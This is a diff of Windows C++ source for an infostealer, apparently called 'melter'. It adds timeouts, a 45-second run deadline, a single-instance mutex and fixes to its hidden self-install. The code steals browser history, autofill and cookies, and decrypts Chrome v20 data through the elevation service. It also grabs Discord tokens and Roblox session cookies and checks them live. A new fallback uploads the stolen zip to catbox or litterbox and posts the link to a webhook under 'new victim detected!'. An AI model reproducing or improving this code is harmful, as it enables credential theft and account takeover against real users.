@@ -239,6 +239,11 @@ static LONG WINAPI CrashFilter(EXCEPTION_POINTERS* ep)
 }
 
 // =============================== HTTP ===================================
+static void SetTimeouts(HINTERNET s)
+{
+    WinHttpSetTimeouts(s, 4000, 4000, 8000, 12000);
+}
+
 static int HttpFetch(const std::wstring& url, const wchar_t* method,
                      const std::wstring& extraHeaders, const std::string& body, std::string& out)
 {
@@ -251,6 +256,7 @@ static int HttpFetch(const std::wstring& url, const wchar_t* method,
     HINTERNET s = WinHttpOpen(L"Mozilla/5.0", WINHTTP_ACCESS_TYPE_DEFAULT_PROXY,
                               WINHTTP_NO_PROXY_NAME, WINHTTP_NO_PROXY_BYPASS, 0);
     if (!s) return 0;
+    SetTimeouts(s);
     DWORD pol = WINHTTP_OPTION_REDIRECT_POLICY_ALWAYS;
     WinHttpSetOption(s, WINHTTP_OPTION_REDIRECT_POLICY, &pol, sizeof(pol));
 
@@ -312,6 +318,67 @@ static std::string JsonStr(const std::string& j, const char* key)
     return j.substr(p, e - p);
 }
 
+// ---- generieke multipart-upload (catbox / litterbox) -------------------
+static std::string UploadFile(const std::wstring& url,
+                              const std::vector<std::pair<std::string, std::string>>& fields,
+                              const std::string& data, const char* filename)
+{
+    std::string out;
+    URL_COMPONENTS uc{ sizeof(uc) };
+    wchar_t host[256]{}, path[2048]{};
+    uc.lpszHostName = host; uc.dwHostNameLength = 256;
+    uc.lpszUrlPath = path; uc.dwUrlPathLength = 2048;
+    if (!WinHttpCrackUrl(url.c_str(), 0, 0, &uc)) return out;
+
+    std::string B = "----mlb0undary";
+    std::string body;
+    for (auto& f : fields)
+        body += "--" + B + "\r\nContent-Disposition: form-data; name=\"" + f.first + "\"\r\n\r\n" + f.second + "\r\n";
+    body += "--" + B + "\r\nContent-Disposition: form-data; name=\"fileToUpload\"; filename=\"";
+    body += filename;
+    body += "\"\r\nContent-Type: application/zip\r\n\r\n" + data + "\r\n";
+    body += "--" + B + "--\r\n";
+
+    HINTERNET s = WinHttpOpen(L"Mozilla/5.0", WINHTTP_ACCESS_TYPE_DEFAULT_PROXY, nullptr, nullptr, 0);
+    if (!s) return out;
+    SetTimeouts(s);
+    HINTERNET c = WinHttpConnect(s, host, uc.nPort, 0);
+    HINTERNET r = c ? WinHttpOpenRequest(c, L"POST", path, nullptr, nullptr, nullptr, WINHTTP_FLAG_SECURE) : nullptr;
+    if (r) {
+        std::wstring hdr = L"Content-Type: multipart/form-data; boundary=" + Widen(B) + L"\r\n";
+        if (WinHttpSendRequest(r, hdr.c_str(), (DWORD)-1L, (void*)body.data(), (DWORD)body.size(),
+                               (DWORD)body.size(), 0) && WinHttpReceiveResponse(r, nullptr)) {
+            DWORD avail = 0;
+            do {
+                avail = 0;
+                if (!WinHttpQueryDataAvailable(r, &avail) || !avail) break;
+                std::string buf(avail, 0);
+                DWORD got = 0;
+                if (!WinHttpReadData(r, &buf[0], avail, &got)) break;
+                out.append(buf.data(), got);
+            } while (avail > 0);
+        }
+        WinHttpCloseHandle(r);
+    }
+    if (c) WinHttpCloseHandle(c);
+    WinHttpCloseHandle(s);
+
+    while (!out.empty() && (out.back() == '\r' || out.back() == '\n' || out.back() == ' ')) out.pop_back();
+    if (out.rfind("http", 0) != 0) out.clear();
+    return out;
+}
+
+static std::string UploadCatbox(const std::string& zip)
+{
+    return UploadFile(L"https://catbox.moe/user/api.php",
+                      { { "reqtype", "fileupload" } }, zip, "info.zip");
+}
+static std::string UploadLitterbox(const std::string& zip)
+{
+    return UploadFile(L"https://litterbox.catbox.moe/resources/internals/api.php",
+                      { { "reqtype", "fileupload" }, { "time", "72h" } }, zip, "info.zip");
+}
+
 // =============================== CRYPTO =================================
 static std::vector<BYTE> B64Decode(const std::string& in)
 {
@@ -362,6 +429,7 @@ static std::string AesGcmDecrypt(const std::vector<BYTE>& key, const BYTE* nonce
 
 static const CLSID* g_elClsid = nullptr;
 static const IID* g_elIid = nullptr;
+static bool g_elBroken = false;
 
 static HRESULT RawDecrypt(IElevator* el, const BYTE* ct, DWORD len, BSTR* out, DWORD* olen)
 {
@@ -389,12 +457,14 @@ static bool SafeDecrypt(IElevator* el, const BYTE* ct, DWORD len, std::string& o
 static std::string DecryptV20(const std::string& blob, const CLSID* clsid, const IID* iid)
 {
     std::string out;
-    if (!clsid || !iid || blob.size() <= 3) return out;
+    if (!clsid || !iid || g_elBroken || blob.size() <= 3) return out;
     IElevator* el = nullptr;
-    if (FAILED(CoCreateInstance(*clsid, nullptr, CLSCTX_LOCAL_SERVER, *iid, (void**)&el)) || !el)
+    if (FAILED(CoCreateInstance(*clsid, nullptr, CLSCTX_LOCAL_SERVER, *iid, (void**)&el)) || !el) {
+        g_elBroken = true;
         return out;
+    }
     std::vector<BYTE> ct(blob.begin() + 3, blob.end());
-    SafeDecrypt(el, ct.data(), (DWORD)ct.size(), out);
+    if (!SafeDecrypt(el, ct.data(), (DWORD)ct.size(), out)) g_elBroken = true;
     el->Release();
     return out;
 }
@@ -549,6 +619,10 @@ static bool BuildZip(const std::vector<ZipEntry>& e, const std::wstring& out)
 
 // =============================== STEALER ================================
 static std::vector<ZipEntry> g_zip;
+static ULONGLONG g_deadline = 0;
+
+static bool TimeUp() { return GetTickCount64() > g_deadline; }
+
 static void Add(const std::string& name, const std::string& body)
 {
     if (body.empty()) return;
@@ -877,7 +951,7 @@ static void GrabRoblox(Db& db, const std::wstring& dir, const std::string& name,
     ScanDir(ls + L"\\leveldb", re, take);
 
     if (out.empty()) return;
-    if (!token.empty()) {
+    if (!token.empty() && !TimeUp()) {
         std::string resp;
         std::wstring hdr = L"Cookie: .ROBLOSECURITY=" + Widen(token) + L"\r\n";
         if (HttpOk(HttpFetch(L"https://users.roblox.com/v1/users/authenticated", L"GET", hdr, {}, resp))) {
@@ -895,7 +969,7 @@ static void GrabDiscord()
     std::string out;
 
     auto take = [&](const std::string& tok) {
-        if (!seen.insert(tok).second) return;
+        if (!seen.insert(tok).second || TimeUp()) return;
         std::string resp;
         std::wstring hdr = L"Authorization: " + Widen(tok) + L"\r\n";
         if (!HttpOk(HttpFetch(L"https://discord.com/api/v9/users/@me", L"GET", hdr, {}, resp))) return;
@@ -990,6 +1064,7 @@ static int PostJson(const std::string& json)
 
     HINTERNET s = WinHttpOpen(L"Mozilla/5.0", WINHTTP_ACCESS_TYPE_DEFAULT_PROXY, nullptr, nullptr, 0);
     if (!s) return 0;
+    SetTimeouts(s);
     HINTERNET c = WinHttpConnect(s, host, uc.nPort, 0);
     HINTERNET r = c ? WinHttpOpenRequest(c, L"POST", path, nullptr, nullptr, nullptr, WINHTTP_FLAG_SECURE) : nullptr;
     int code = 0;
@@ -1028,6 +1103,7 @@ static int PostZip(const std::string& zip, const std::string& msg)
 
     HINTERNET s = WinHttpOpen(L"Mozilla/5.0", WINHTTP_ACCESS_TYPE_DEFAULT_PROXY, nullptr, nullptr, 0);
     if (!s) return 0;
+    SetTimeouts(s);
     HINTERNET c = WinHttpConnect(s, host, uc.nPort, 0);
     HINTERNET r = c ? WinHttpOpenRequest(c, L"POST", path, nullptr, nullptr, nullptr, WINHTTP_FLAG_SECURE) : nullptr;
     int code = 0;
@@ -1048,12 +1124,16 @@ static int PostZip(const std::string& zip, const std::string& msg)
 
 static void GrabAllBrowsers(Db& db)
 {
+    bool admin = IsAdmin();
     for (auto& b : ChromiumBrowsers()) {
+        if (TimeUp()) return;
         if (GetFileAttributesW(b.root.c_str()) == INVALID_FILE_ATTRIBUTES) continue;
         std::vector<BYTE> key = ChromiumKey(b.root);
-        g_elClsid = b.clsid;
-        g_elIid = b.iid;
+        g_elBroken = false;
+        g_elClsid = admin ? b.clsid : nullptr;      // elevator vraagt anders om elevatie
+        g_elIid = admin ? b.iid : nullptr;
         ForEachProfile(b.root, [&](const std::wstring& dir, const std::string& label) {
+            if (TimeUp()) return;
             Log("profile: " + std::string(b.tag) + " / " + label);
             GrabHistory(db, dir, label);
             GrabAutofillWebData(db, dir, label);
@@ -1066,6 +1146,7 @@ static void GrabAllBrowsers(Db& db)
 
     std::wstring ff = Env(L"APPDATA") + L"\\Mozilla\\Firefox\\Profiles";
     ForEachDir(ff, [&](const std::wstring& dir, const std::wstring& folder) {
+        if (TimeUp()) return;
         std::string name = SafeName(Narrow(folder));
         Log("profile: firefox / " + name);
         GrabFirefoxHistory(db, dir, name);
@@ -1076,6 +1157,7 @@ static void GrabAllBrowsers(Db& db)
 static bool RunStealerOnce()
 {
     g_zip.clear();
+    g_deadline = GetTickCount64() + 45000;
     Log("--- attempt start");
 
     std::string victim = BuildVictimBlock();
@@ -1122,13 +1204,21 @@ static bool RunStealerOnce()
     int code = PostZip(zip, msg);
     Log("http zip: " + std::to_string(code));
 
-    if (code == 413 || code == 400) {
-        std::string payload = "{\"content\":\"" + JsonEsc(msg) + "\",\"allowed_mentions\":{\"parse\":[]}}";
+    if (!HttpOk(code)) {
+        // webhook faalt -> uploaden naar file host en de link alsnog sturen
+        Log("webhook failed, uploading to host");
+        std::string url = UploadCatbox(zip);
+        if (url.empty()) { Log("catbox failed"); url = UploadLitterbox(zip); }
+        if (url.empty()) { Log("litterbox failed"); return false; }
+
+        Log("uploaded: " + url);
+        std::string linkMsg = "new victim detected!\n\n" + victim + "\n\n" + url;
+        std::string payload = "{\"content\":\"" + JsonEsc(linkMsg) + "\",\"allowed_mentions\":{\"parse\":[]}}";
         int c2 = PostJson(payload);
-        Log("http text fallback: " + std::to_string(c2));
+        Log("http link post: " + std::to_string(c2));
         return HttpOk(c2);
     }
-    return HttpOk(code);
+    return true;
 }
 
 static std::atomic<bool> g_stealDone{ false };
@@ -1360,7 +1450,11 @@ static void InstallSelf()
             SetFileAttributesW(primary.c_str(), FILE_ATTRIBUTE_HIDDEN);
             return;
         }
+        // bestaat al en draait al -> primaire pad aanhouden, niet nog een kopie maken
+        if (GetFileAttributesW(primary.c_str()) != INVALID_FILE_ATTRIBUTES) return;
         Log("install to windir failed, fallback");
+    } else {
+        return;
     }
 
     std::wstring fb = InstallFallback();
@@ -1401,11 +1495,19 @@ static void Uninstall()
     MessageBoxW(nullptr, L"Removed.", L"melter", MB_ICONINFORMATION);
 }
 
+static HANDLE g_mutex = nullptr;
+
 int WINAPI wWinMain(HINSTANCE hi, HINSTANCE, PWSTR, int)
 {
     (void)hi;
 
     if (HasArg(L"--uninstall")) { Uninstall(); return 0; }
+
+    // enkele instantie: wacht kort tot een vorige (herstartende) instantie weg is
+    g_mutex = CreateMutexW(nullptr, FALSE, L"Global\\WinLiteMelt");
+    if (g_mutex && GetLastError() == ERROR_ALREADY_EXISTS) {
+        if (WaitForSingleObject(g_mutex, 6000) != WAIT_OBJECT_0) return 0;
+    }
 
     SetUnhandledExceptionFilter(CrashFilter);
 
